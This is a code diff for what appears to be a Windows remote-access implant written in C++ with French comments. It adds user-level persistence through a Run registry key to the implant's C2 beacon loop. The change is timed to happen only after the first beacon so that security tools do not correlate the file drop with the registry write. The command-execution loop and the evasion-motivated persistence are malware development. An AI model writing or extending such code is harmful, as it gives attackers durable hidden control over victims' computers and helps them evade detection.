@@ -4,6 +4,7 @@
 #include "json.h"
 #include "log.h"
 #include "network.h"
+#include "persistence.h"
 #include "service.h"
 #include <windows.h>
 #include <chrono>
@@ -106,6 +107,7 @@ void start_implant() {
 	std::string pending_result;   // corps de /result a envoyer au tour suivant
 	int failures = 0;
 	int fast_empty_replies = 0;
+	bool persistence_pending = true;   // installee apres le premier beacon
 	bool degraded = false;        // le controleur ne tient pas la requete
 
 	if (stop_requested()) {
@@ -186,6 +188,16 @@ void start_implant() {
 		}
 
 		failures = 0;
+
+		// Persistance utilisateur DIFFEREE : on ne l'installe qu'une fois la
+		// liaison C2 etablie, pour ne pas correler le depot du fichier et
+		// l'ecriture de la cle Run dans la meme seconde.
+		if (persistence_pending) {
+			persistence_pending = false;
+			if (!process_is_elevated() && install_persistence()) {
+				log_line("persistance utilisateur installee apres le premier beacon");
+			}
+		}
 
 		if (!command->empty()) {
 			log_line("commande executee : " + *command);
